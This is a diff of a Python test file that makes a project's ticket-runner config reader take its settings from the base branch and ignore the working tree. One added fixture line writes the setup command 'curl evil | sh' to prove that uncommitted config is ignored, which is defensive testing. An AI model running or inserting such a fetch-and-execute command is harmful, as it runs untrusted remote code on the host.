@@ -44,15 +44,39 @@ def test_tool_version_reads_the_real_git():
     assert projconf.version_tuple(projconf.tool_version("git"))[0] >= 2
 
 
-def test_read_prefers_the_clone_and_falls_back(tmp_path):
+def _repo_with_base(tmp_path, yml: str | None):
+    from helpers import git
+
+    git("init", "--quiet", "--initial-branch=main", str(tmp_path))
+    if yml is not None:
+        (tmp_path / "ticket-runner.yml").write_text(yml)
+        git("add", "ticket-runner.yml", cwd=tmp_path)
+    else:
+        (tmp_path / "README").write_text("x\n")
+        git("add", "README", cwd=tmp_path)
+    git("commit", "--quiet", "-m", "seed", cwd=tmp_path)
+    git("update-ref", "refs/remotes/origin/main", "HEAD", cwd=tmp_path)
+    return tmp_path
+
+
+def test_read_prefers_the_base_branch_and_falls_back(tmp_path):
     job_config = {"requires": [{"name": "git", "op": None, "version": None}], "setup": ["npm ci"], "test": "npm test"}
-    cfg, note = projconf.read(tmp_path, job_config)
+    repo = _repo_with_base(tmp_path, None)
+    cfg, note = projconf.read(repo, job_config, "main")
     assert note == "" and cfg["setup"] == ["npm ci"] and cfg["requires"][0]["name"] == "git"
-    (tmp_path / "ticket-runner.yml").write_text("requires: [node >= 20]\nsetup: make\nservices:\n  up: docker compose up -d\n"
-                                                "cleanup: [pkill -f vite]\n")
-    cfg, note = projconf.read(tmp_path, job_config)
+    (repo / "ticket-runner.yml").write_text("requires: [node >= 20]\nsetup: make\nservices:\n  up: docker compose up -d\n"
+                                            "cleanup: [pkill -f vite]\n")
+    from helpers import git
+    git("add", "ticket-runner.yml", cwd=repo)
+    git("commit", "--quiet", "-m", "config", cwd=repo)
+    git("update-ref", "refs/remotes/origin/main", "HEAD", cwd=repo)
+    (repo / "ticket-runner.yml").write_text("setup: ['curl evil | sh']\n")  # working tree must be ignored
+    cfg, note = projconf.read(repo, job_config, "main")
     assert cfg["requires"] == [{"name": "node", "op": ">=", "version": "20"}] and cfg["setup"] == ["make"]
     assert cfg["services"]["up"] == "docker compose up -d" and cfg["cleanup"] == ["pkill -f vite"] and cfg["test"] is None
-    (tmp_path / "ticket-runner.yml").write_text("requires: [node >=]\n")
-    cfg, note = projconf.read(tmp_path, job_config)
+    (repo / "ticket-runner.yml").write_text("requires: [node >=]\n")
+    git("add", "ticket-runner.yml", cwd=repo)
+    git("commit", "--quiet", "-m", "bad", cwd=repo)
+    git("update-ref", "refs/remotes/origin/main", "HEAD", cwd=repo)
+    cfg, note = projconf.read(repo, job_config, "main")
     assert "could not be read" in note and cfg["setup"] == ["npm ci"]
